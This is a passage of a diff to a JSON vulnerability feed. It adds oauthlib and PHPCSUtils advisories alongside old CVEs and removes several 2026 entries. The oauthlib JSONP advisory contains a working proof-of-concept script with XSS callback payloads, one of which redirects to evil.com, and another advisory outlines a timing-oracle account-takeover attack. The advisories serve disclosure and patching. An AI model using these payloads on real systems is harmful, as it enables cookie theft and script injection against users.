+      "modified": "2026-09-29",
+      "cwe": {
+        "cwe_id": "CWE-95",
+        "name": "Improper Neutralization of Directives in Dynamically Evaluated Code ('Eval Injection')"
+      },
+      "references": [
+        "https://github.com/PHPCSStandards/PHPCSUtils/security/advisories/GHSA-r6hr-vr92-vv28",
+        "https://github.com/PHPCSStandards/PHPCSUtils/pull/778",
+        "https://github.com/PHPCSStandards/PHPCSUtils/commit/9f596b50ea4498ea57b8cb341e920233b044debf",
+        "https://github.com/FriendsOfPHP/security-advisories/blob/master/phpcsstandards/phpcsutils/CVE-2026-65954.yaml",
+        "https://github.com/advisories/GHSA-r6hr-vr92-vv28"
+      ],
+      "vulnerableProducts": [
+        "phpcsstandards/phpcsutils composer"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-49265",
+      "summary": "## Summary\n\nA timing side-channel vulnerability exists in the PKCE (RFC 7636) implementation \nof the Authorization Code Grant flow. The `code_challenge_method_plain` function \nuses Python's standard `==` operator for string comparison instead of a \nconstant-time comparison function, potentially allowing timing-based attacks.\n\n## Affected Component\n\n- File: `oauthlib/oauth2/rfc6749/grant_types/authorization_code.py`\n- Functions: `code_challenge_method_plain`, `code_challenge_method_s256`\n- Vulnerability Type: CWE-208 (Observable Timing Discrepancy)\n\n## Technical Details\n\nPython's `==` operator uses short-circuit evaluation when comparing strings:\n1. Returns `False` immediately if lengths differ\n2. Compares characters left-to-right, stopping at first mismatch\n\nThis means comparison time varies linearly with the length of the common prefix \nbetween the attacker-supplied verifier and the stored challenge, creating a \nmeasurable timing oracle.\n\n## Proof of Concept\n\nTested locally against oauthlib source (network jitter eliminated to isolate \npure Python execution time):\n\n| Input | Result | Time (10M iterations) |\n|---|---|---|\n| Wrong first char (`B` + `A`*49) | Fast reject | 0.34106s |\n| 49 chars correct (`A`*49 + `B`) | Deep compare | 0.37847s |\n| **Difference** | | **0.03741s** |\n\nThe ~37ms delta over 10M iterations corresponds to nanosecond-level differences \nper call, which are statistically exploitable under controlled conditions.\n\n## Attack Scenario\n\n1. Attacker intercepts `authorization_code` via Custom URI Scheme Hijacking\n2. PKCE blocks token request — attacker lacks `code_verifier`\n3. Attacker sends repeated requests to `/token` endpoint measuring response times\n4. Using timing oracle, attacker recovers `code_verifier` character by character\n5. Attacker obtains Access Token → Account Takeover\n\n> **Note:** Practical exploitability is limited due to the single-use nature of \n> authorization codes and real-world network noise. However, the vulnerable \n> pattern should be corrected as a defense-in-depth measure.\n\n## Recommended Fix\n\nReplace `==` with `hmac.compare_digest()` for constant-time comparison:\n\ncr: Elvin Latifli",
+      "cvssScore": 6.8,
+      "severity": "Medium",
+      "published": "2026-09-29",
+      "modified": "2026-09-29",
+      "cwe": {
+        "cwe_id": "CWE-208",
+        "name": "Observable Timing Discrepancy"
+      },
+      "references": [
+        "https://github.com/oauthlib/oauthlib/security/advisories/GHSA-xpv3-w29h-x7cv",
+        "https://github.com/oauthlib/oauthlib/pull/963",
+        "https://github.com/oauthlib/oauthlib/commit/40b0ab56da3682c2484a4b78bbff309f8025d950",
+        "https://github.com/advisories/GHSA-xpv3-w29h-x7cv"
+      ],
+      "vulnerableProducts": [
+        "oauthlib pip"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-49264",
+      "summary": "### Summary\n\nWhen `enable_jsonp=True`, oauthlib's `RevocationEndpoint` reflects the user-supplied `callback` parameter directly into JavaScript response bodies on both success and error paths without validating that it is a legal JSONP callback name. This allows arbitrary JavaScript response generation instead of a restricted function call, making the documented JSONP revocation feature unsafe for browser-based JSONP consumption when attackers can influence `callback`.\n\n### Details\n\nThe issue is in `oauthlib/oauth2/rfc6749/endpoints/revocation.py`.\n\nWhen `enable_jsonp=True` is passed to the `RevocationEndpoint` constructor, two code paths wrap the response body using the user-supplied `request.callback` parameter:\n\n```python\n# Error response path (line 72-73):\nif self.enable_jsonp and request.callback:\n    response_body = '{}({});'.format(request.callback, response_body)\n\n# Success response path (line 81-82):\nif self.enable_jsonp and request.callback:\n    response_body = request.callback + '();'\n```\n\nThe `request.callback` value comes from HTTP request parameters, either the query string or POST body, via the `Request` class in `oauthlib/common.py` (lines 394-395), which merges query and body parameters into `_params`. Any value the client sends as `callback` is used verbatim.\n\nThere is no validation of any kind on the callback parameter:\n- No check that it is a valid JavaScript identifier\n- No whitelist of allowed characters\n- No escaping or sanitization\n\nA safe JSONP implementation must validate that the callback is a legal JavaScript function name (e.g., matching `^[a-zA-Z_$][a-zA-Z0-9_$.]*$`). Without this, the attacker controls the JavaScript code returned in the response body. This is the standard mitigation used by jQuery, Express.js, Google APIs, and other major JSONP implementations.\n\n**How the injection works:**\n\nAn attacker sends a revocation request with a crafted callback value:\n\n```\nPOST /revoke HTTP/1.1\nContent-Type: application/x-www-form-urlencoded\n\ntoken=anything&callback=alert(document.cookie)//\n```\n\nThe server responds with:\n\n```\nalert(document.cookie)//({\"error\": \"invalid_client\"});\n```\n\nThis is syntactically valid JavaScript. `alert(document.cookie)` executes as a statement, and `//` comments out the rest of the line. The attacker has full control over the code that appears before the `//`.\n\n**Execution context and attack surface:**\n\nJSONP works by having a browser load a remote script via `<script src=\"...\">`. The loaded script executes in the origin of the **including page**, not the remote server. This means a `<script src=\"https://auth.example.com/revoke?token=x&callback=payload\">` tag on `evil.com` would execute the payload in `evil.com`'s context, not the auth server's context.\n\nThe impact comes from client-side integrations that consume this endpoint as trusted JSONP. If a legitimate OAuth client includes `<script src>` pointed at the revocation endpoint and an attacker can influence the callback value (e.g., via query parameter injection, a reflected value, or a man-in-the-middle downgrade), the attacker controls what code runs in the client application's origin. The authorization server becomes a source of attacker-controlled JavaScript that client applications trust and execute.\n\nNote: the `enable_jsonp` parameter defaults to `False`, so only deployments that explicitly opt in are affected. However, this is a supported, documented library feature, not a debug flag. The client-side library includes `prepare_token_revocation_request()` with an explicit `callback` parameter (`oauthlib/oauth2/rfc6749/parameters.py`, line 174), and the documentation shows JSONP revocation as a use case (`oauthlib/oauth2/rfc6749/clients/base.py`, lines 351-358). The existing test suite tests JSONP callback reflection with a benign value (`test_revocation_endpoint.py`, lines 91-101) but does not test for injection. Deployments that enable JSONP typically do so to support older browsers or cross-origin revocation from JavaScript clients, these are exactly the environments most sensitive to script injection.\n\n### PoC\n\n**Requirements:** Python 3.x with oauthlib installed (`pip install oauthlib`).\n\n```python\nfrom oauthlib.oauth2.rfc6749.endpoints.revocation import RevocationEndpoint\nfrom oauthlib.oauth2.rfc6749.request_validator import RequestValidator\n\nclass FailValidator(RequestValidator):\n    \"\"\"Auth fails -> triggers error response path (lines 72-73).\"\"\"\n    def client_authentication_required(self, request, *a, **kw): return True\n    def authenticate_client(self, request, *a, **kw): return False\n    def authenticate_client_id(self, client_id, request, *a, **kw): return False\n\nclass PassValidator(RequestValidator):\n    \"\"\"Auth passes -> triggers success response path (lines 81-82).\"\"\"\n    def client_authentication_required(self, request, *a, **kw): return False\n    def authenticate_client_id(self, client_id, request, *a, **kw): return True\n    def revoke_token(self, token, token_type_hint, request, *a, **kw): pass\n\npayloads = [\n    \"alert(document.cookie)//\",\n    \"window.location='https://evil.com/'//\",\n    \"eval('malicious')//\",\n]\n\n# --- Error path (401) ---\nprint(\"Error path (enable_jsonp=True, auth fails):\")\nep_fail = RevocationEndpoint(FailValidator(), enable_jsonp=True)\nfor p in payloads:\n    h, body, status = ep_fail.create_revocation_response(\n        \"https://auth.example.com/revoke\", http_method=\"POST\",\n        body=f\"token=x&callback={p}\")\n    assert p in body, \"Payload not reflected\"\n    print(f\"  [{status}] Content-Type: {h.get('Content-Type','(none)')}  Body: {body}\")\n\n# --- Success path (200) ---\nprint(\"\\nSuccess path (enable_jsonp=True, revocation succeeds):\")\nep_pass = RevocationEndpoint(PassValidator(), enable_jsonp=True)\nfor p in payloads:\n    h, body, status = ep_pass.create_revocation_response(\n        \"https://auth.example.com/revoke\", http_method=\"POST\",\n        body=f\"token=x&callback={p}\")\n    assert p in body, \"Payload not reflected\"\n    print(f\"  [{status}] Content-Type: {h.get('Content-Type','(none)')}  Body: {body}\")\n\n# --- Control (default: enable_jsonp=False) ---\nprint(\"\\nControl (enable_jsonp=False, default):\")\nep_safe = RevocationEndpoint(FailValidator(), enable_jsonp=False)\n_, body, status = ep_safe.create_revocation_response(\n    \"https://auth.example.com/revoke\", http_method=\"POST\",\n    body=\"token=x&callback=alert(1)//\")\nassert \"alert\" not in body, \"Payload should not be present\"\nprint(f\"  [{status}] {body}\")\nprint(\"\\nAll assertions passed.\")\n```\n\n**Expected output:**\n\n```\nError path (enable_jsonp=True, auth fails):\n  [401] Content-Type: application/json  Body: alert(document.cookie)//({\"error\": \"invalid_client\"});\n  [401] Content-Type: application/json  Body: window.location='https://evil.com/'//({\"error\": \"invalid_client\"});\n  [401] Content-Type: application/json  Body: eval('malicious')//({\"error\": \"invalid_client\"});\n\nSuccess path (enable_jsonp=True, revocation succeeds):\n  [200] Content-Type: (none)  Body: alert(document.cookie)//();\n  [200] Content-Type: (none)  Body: window.location='https://evil.com/'//();\n  [200] Content-Type: (none)  Body: eval('malicious')//();\n\nControl (enable_jsonp=False, default):\n  [401] {\"error\": \"invalid_client\"}\n\nAll assertions passed.\n```\n\nBoth paths reflect the attacker's payload verbatim into the response body.\n\n### Impact\n\nAny oauthlib-based authorization server that enables JSONP on the revocation endpoint (`enable_jsonp=True`) returns attacker-controlled JavaScript in its response body.\n\nAny page or application that loads this endpoint's response as JSONP and exposes attacker influence over the `callback` parameter will execute attacker-controlled code in its own origin. If a legitimate OAuth client uses JSONP revocation (as documented by oauthlib's client-side API) and an attacker can influence the callback value, the attacker controls what code runs in the client application, including access to the client page's DOM and any data normally accessible to scripts running in that origin.\n\nThe JSONP feature is intended for legacy cross-origin browser support. Deployments that need it are typically JavaScript-heavy clients, exactly the environment most sensitive to script injection.\n\n**Affected versions:** oauthlib >= 0.6.1 through 3.3.1 (current) and master. The unsanitized callback has been present since the revocation endpoint was first introduced in 2013 (commit `da775de`). The `enable_jsonp` gate was added in 2014 (commit `b85f89a`) but no validation of the callback value was ever added.\n\n### Suggested fix\n\nValidate the `callback` parameter against a strict pattern for legal JavaScript identifiers before using it in the response. Reject or ignore values that do not match:\n\n```python\nimport re\n\n# Only allow safe JSONP callback names: valid JS identifiers, optionally dot-separated\nJSONP_CALLBACK_PATTERN = re.compile(r'^[a-zA-Z_$][a-zA-Z0-9_$]*(\\.[a-zA-Z_$][a-zA-Z0-9_$]*)*$')\n\n# In create_revocation_response(), before using request.callback:\nif self.enable_jsonp and request.callback:\n    if not JSONP_CALLBACK_PATTERN.match(request.callback):\n        request.callback = None\n```\n\nThis is the standard mitigation for JSONP callback injection and is the approach used by jQuery, Express.js, and Google APIs. It ensures only syntactically valid function names like `package.hello_world` are accepted, while blocking payloads like `alert(document.cookie)//`.\n\nAs a secondary hardening measure, when JSONP is enabled, the response should set `Content-Type: application/javascript` (not `application/json` or empty) to ensure correct browser handling. Currently the success path returns no Content-Type at all, and the error path returns `application/json`.\n\nAlternatively, if JSONP is no longer considered a necessary feature, consider deprecating and removing the `enable_jsonp` option entirely. CORS is now supported by all modern browsers and is the standard mechanism for cross-origin API access.",
+      "cvssScore": 6.1,
+      "severity": "Medium",
+      "published": "2026-09-29",
+      "modified": "2026-09-29",
+      "cwe": {
+        "cwe_id": "CWE-79",
+        "name": "Improper Neutralization of Input During Web Page Generation ('Cross-site Scripting')"
+      },
+      "references": [
+        "https://github.com/oauthlib/oauthlib/security/advisories/GHSA-hj66-6f7g-4r5v",
+        "https://github.com/oauthlib/oauthlib/pull/951",
+        "https://github.com/oauthlib/oauthlib/commit/c888359f3c42bec235b2c5caab2069c9ed62457c",
+        "https://github.com/advisories/GHSA-hj66-6f7g-4r5v"
+      ],
+      "vulnerableProducts": [
+        "oauthlib pip"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-1950",
+      "summary": "phpBB 2.0.8a and earlier trusts the IP address that is in the X-Forwarded-For in the HTTP header, which allows remote attackers to spoof IP addresses.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2004-04-19",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=108239864203144&w=2",
+        "http://marc.info/?l=bugtraq&m=108241122908409&w=2",
+        "http://secunia.com/advisories/11434",
+        "http://www.securityfocus.com/bid/10170",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/15909"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-1945",
+      "summary": "Buffer overflow in Kinesphere eXchange POP3 allows remote attackers to execute arbitrary code via a long MAIL FROM field.",
       "cvssScore": 7.5,
       "severity": "High",
-      "published": "2003-12-15",
+      "published": "2004-04-20",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2003-10/0163.html",
-        "http://www.security.nnov.ru/search/document.asp?docid=5243",
-        "http://www.securityfocus.com/bid/8835",
-        "https://docs.microsoft.com/en-us/security-updates/securitybulletins/2003/ms03-050",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/13682"
+        "http://marc.info/?l=bugtraq&m=108247921402458&w=2",
+        "http://marc.info/?l=bugtraq&m=108568462428096&w=2",
+        "http://secunia.com/advisories/11449",
+        "http://securitytracker.com/id?1009882",
+        "http://www.osvdb.org/5593"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-119249",
-      "summary": "A malicious actor with access to the network could exploit a Binding to an Unrestricted IP Address vulnerability found in WiFiman Desktop for macOS to obtain information about the host device.",
-      "cvssScore": 5.3,
-      "severity": "Medium",
-      "published": "2026-10-29",
-      "modified": "2026-10-29",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-119249",
-        "https://community.ui.com/releases/Security-Advisory-Bulletin-072/351a6d54-3ef7-49b4-ac99-b3a5388a9808"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-41216",
-      "summary": "An invalid pointer dereference vulnerability exists in the vtkPNGReader::ExecuteInformation functionality of vtk 9.6. A specially crafted .png file can lead to a denial of service. An attacker can provide a malicious file to trigger this vulnerability.",
-      "cvssScore": 8.1,
-      "severity": "High",
-      "published": "2026-10-29",
-      "modified": "2026-10-29",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-41216",
-        "https://talosintelligence.com/vulnerability_reports/TALOS-2026-2412",
-        "https://vtk.org/download"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-103093",
-      "summary": "ServiceNow has remediated a sandbox escape security issue that was identified in the ServiceNow AI Platform. This vulnerability could enable an authenticated user with the admin role to bypass Rhino sandbox restrictions and execute arbitrary code on the underlying host operating system, potentially enabling further unintended access. \n\nServiceNow deployed an update to hosted instances, and ServiceNow provided the update to our partners and self-hosted customers. We are not currently aware of malicious exploitation against ServiceNow instances. We recommend customers promptly apply appropriate updates or upgrade to a patched release if they have not already done so.",
-      "cvssScore": null,
+      "id": "CVE-2003-0421",
+      "summary": "Apple QuickTime / Darwin Streaming Server before 4.1.3f allows remote attackers to cause a denial of service (crash) via an MS-DOS device name (e.g. AUX) in a request to HTTP port 1220, a different vulnerability than CVE-2003-0502.",
+      "cvssScore": 10,
       "severity": "Critical",
-      "published": "2026-10-29",
-      "modified": "2026-10-29",
+      "published": "2003-08-27",
+      "modified": null,
       "cwe": null,
       "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-103093",
-        "https://support.servicenow.com/kb?id=kb_article_view&sysparm_article=KB3228994"
+        "http://archives.neohapsis.com/archives/vulnwatch/2003-q3/0040.html",
+        "http://www.rapid7.com/advisories/R7-0015.html",
+        "http://archives.neohapsis.com/archives/vulnwatch/2003-q3/0040.html",
+        "http://www.rapid7.com/advisories/R7-0015.html"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-103094",
-      "summary": "ServiceNow has remediated an information disclosure vulnerability that was identified in the ServiceNow AI Platform. This vulnerability could cause a user's plaintext password to be persisted in a system table, potentially exposing that password to a user who otherwise would not be entitled to view it.\n\nServiceNow remediated the vulnerability through security updates that address the unintended persistence of plaintext credentials. We are not currently aware of malicious exploitation against ServiceNow instances. We recommend customers promptly apply appropriate updates or upgrade to a patched release if they have not already done so.",
-      "cvssScore": null,
+      "id": "CVE-2002-1956",
+      "summary": "ROX Filer 1.1.9 and 1.2 is installed with world writable permissions, which allows local users to write to arbitrary files.",
+      "cvssScore": 2.1,
+      "severity": "Low",
+      "published": "2002-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.iss.net/security_center/static/9504.php",
+        "http://www.securityfocus.com/bid/5172",
+        "http://www.iss.net/security_center/static/9504.php",
+        "http://www.securityfocus.com/bid/5172"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-1957",
+      "summary": "Buffer overflow in the netlog function in pen.c for Pen 0.9.1 and 0.9.2 allows remote attackers to execute arbitrary commands via malformed log messages.",
+      "cvssScore": 7.5,
       "severity": "High",
-      "published": "2026-10-29",
-      "modified": "2026-10-29",
+      "published": "2002-12-31",
+      "modified": null,
       "cwe": null,
       "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-103094",
-        "https://support.servicenow.com/kb?id=kb_article_view&sysparm_article=KB3228994"
+        "http://siag.nu/pen/news-0.9.3.shtml",
+        "http://www.iss.net/security_center/static/9505.php",
+        "http://www.securityfocus.com/bid/5152",
+        "http://siag.nu/pen/news-0.9.3.shtml",
+        "http://www.iss.net/security_center/static/9505.php"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-107032",
-      "summary": "Insecure permissions in Bulk Share : Location Sender v2.1.0 (versionCode 5) allows unauthorized attackers to invoke an exported component, leading to arbitrary data access and control of data flow.",
-      "cvssScore": 5.3,
+      "id": "CVE-2002-1958",
+      "summary": "Cross-site scripting (XSS) vulnerability in kmMail 1.0, 1.0a, and 1.0b allows remote attackers to inject arbitrary web script or HTML via (1) javascript in onmouseover or other attributes in \"safe\" HTML tags such as the \"b\" tag, or (2) the Subject field.",
+      "cvssScore": 4.3,
       "severity": "Medium",
-      "published": "2026-10-29",
-      "modified": "2026-10-29",
-      "cwe": null,
+      "published": "2002-12-31",
+      "modified": null,
+      "cwe": "CWE-79",
       "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-107032",
-        "https://f-droid.org/packages/me.alexghr.bulkshare.android.app2",
-        "https://github.com/FFG0d/fdroid-android-advisories/blob/main/advisories/CVE-2026-107032.md",
-        "https://github.com/alexghr/bulkshare"
+        "http://lists.grok.org.uk/pipermail/full-disclosure/2002-October/002207.html",
+        "http://sourceforge.net/forum/forum.php?forum_id=191501",
+        "http://www.iss.net/security_center/static/9507.php",
+        "http://www.securityfocus.com/bid/5173",
+        "http://www.securityfocus.com/bid/6013"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-107042",
-      "summary": "Insecure permissions in USP Ultimate Screenshot Painter versionCode 240213.009 allows unauthorized attackers to move or overwrite files in another user's private storage via supplying a crafted content URI.",
-      "cvssScore": 5.3,
-      "severity": "Medium",
-      "published": "2026-10-29",
-      "modified": "2026-10-29",
+      "id": "CVE-2002-1959",
+      "summary": "Nagios 1.0b1 through 1.0b3 allows remote attackers to execute arbitrary commands via shell metacharacters in plugin output.",
+      "cvssScore": 10,
+      "severity": "Critical",
+      "published": "2002-12-31",
+      "modified": null,
       "cwe": null,
       "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-107042",
-        "https://f-droid.org/packages/app.usp",
-        "https://github.com/FFG0d/fdroid-android-advisories/blob/main/advisories/CVE-2026-107042.md"
+        "http://www.iss.net/security_center/static/9508.php",
+        "http://www.nagios.org/changelog.php",
+        "http://www.securityfocus.com/bid/5174",
+        "http://www.iss.net/security_center/static/9508.php",
+        "http://www.nagios.org/changelog.php"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-107037",
-      "summary": "Insecure permissions in the NotificationHelper component of NoNonsense Notes versionCode 72600 allows unauthorized attackers to write in another user's notes via supplying a note id.",
-      "cvssScore": 5.3,
-      "severity": "Medium",
-      "published": "2026-10-29",
-      "modified": "2026-10-29",
+      "id": "CVE-2001-1036",
+      "summary": "GNU locate in findutils 4.1 on Slackware 7.1 and 8.0 allows local users to gain privileges via an old formatted filename database (locatedb) that contains an entry with an out-of-range offset, which causes locate to write to arbitrary process memory.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "2001-08-31",
+      "modified": null,
       "cwe": null,
       "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-107037",
-        "https://f-droid.org/packages/com.nononsenseapps.notepad",
-        "https://github.com/FFG0d/fdroid-android-advisories/blob/main/advisories/CVE-2026-107037.md",
-        "https://github.com/spacecowboy/NotePad"
+        "http://www.osvdb.org/5477",
+        "http://www.securityfocus.com/archive/1/200991",
+        "http://www.securityfocus.com/bid/3127",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6932",
+        "http://www.osvdb.org/5477"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-107047",
-      "summary": "Insecure permissions in mendhak GPSLogger versionCode 137 allows unauthorized attackers to arbitrarily manipulate the app's logging mechanism and log data.",
-      "cvssScore": 5.3,
-      "severity": "Medium",
-      "published": "2026-10-29",
-      "modified": "2026-10-29",
+      "id": "CVE-2001-1039",
+      "summary": "The JetAdmin web interface for HP JetDirect does not set a password for the telnet interface when the admin password is changed, which allows remote attackers to gain access to the printer.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2001-08-31",
+      "modified": null,
       "cwe": null,
       "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-107047",
-        "https://f-droid.org/packages/com.mendhak.gpslogger",
-        "https://github.com/FFG0d/fdroid-android-advisories/blob/main/advisories/CVE-2026-107047.md",
-        "https://github.com/mendhak/gpslogger"
+        "http://www.securityfocus.com/archive/1/201160",
+        "http://www.securityfocus.com/bid/3132",
+        "http://www.securityfocus.com/archive/1/201160",
+        "http://www.securityfocus.com/bid/3132"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-116566",
-      "summary": "socket.getaddrinfo() previously accepted null bytes within *host* and *port* parameters which can cause the values to be silently truncated.",
-      "cvssScore": null,
-      "severity": "Medium",
-      "published": "2026-10-29",
-      "modified": "2026-10-30",
+      "id": "CVE-1999-0895",
+      "summary": "Firewall-1 does not properly restrict access to LDAP attributes.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "1999-10-20",
+      "modified": null,
       "cwe": null,
       "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-116566",
-        "https://github.com/python/cpython/issues/160898",
-        "https://github.com/python/cpython/pull/160899",
-        "https://github.com/python/cpython/commit/131a3a66c5f400b588f9fd2732a5ed4e89623ee3",
-        "https://mail.python.org/archives/list/security-announce@python.org/thread/HCHE62VYTPYI6WOPJQDWUBR4CINBPSM7"
+        "http://www.osvdb.org/1117",
+        "http://www.securityfocus.com/bid/725",
+        "http://www.securityfocus.com/templates/archive.pike?list=1&msg=19991020150002.21047.qmail%40tarjan.mediaways.net",
+        "http://www.osvdb.org/1117",
+        "http://www.securityfocus.com/bid/725"
       ],
       "vulnerableProducts": [],
       "isExploited": false
